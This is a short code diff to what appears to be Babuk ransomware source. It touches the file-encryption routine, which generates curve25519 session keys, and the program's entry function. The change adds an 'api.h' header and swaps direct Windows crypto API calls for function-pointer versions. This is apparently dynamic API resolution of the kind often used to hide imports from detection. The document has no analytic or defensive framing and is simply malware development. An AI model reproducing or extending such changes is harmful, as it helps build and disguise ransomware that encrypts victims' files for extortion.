@@ -18,6 +18,7 @@
 #include "args.h"
 #include "identity.h"
 #include "strblob.h"
+#include "api.h"
 
 #pragma comment(lib, "iphlpapi.lib")
 #pragma comment(lib, "netapi32.lib")
@@ -204,7 +205,7 @@ void _encrypt_file(WCHAR* filePath) {
             if (hFile != INVALID_HANDLE_VALUE) {
                 GetFileSizeEx(hFile, &fileSize);
                 if (BYTE* ioBuffer = (BYTE*)_halloc(CONST_CHUNK)) {
-                    CryptGenRandom(hProv, 32, babuk_session.curve25519_private);
+                    pCryptGenRandom(hProv, 32, babuk_session.curve25519_private);
                     babuk_session.curve25519_private[0] &= 248;
                     babuk_session.curve25519_private[31] &= 127;
                     babuk_session.curve25519_private[31] |= 64;
@@ -761,7 +762,7 @@ void entry() {
             _dbg_uninitialize();
         }
 
-        CryptReleaseContext(hProv, 0);
+        pCryptReleaseContext(hProv, 0);
     }
 
     ExitProcess(0);
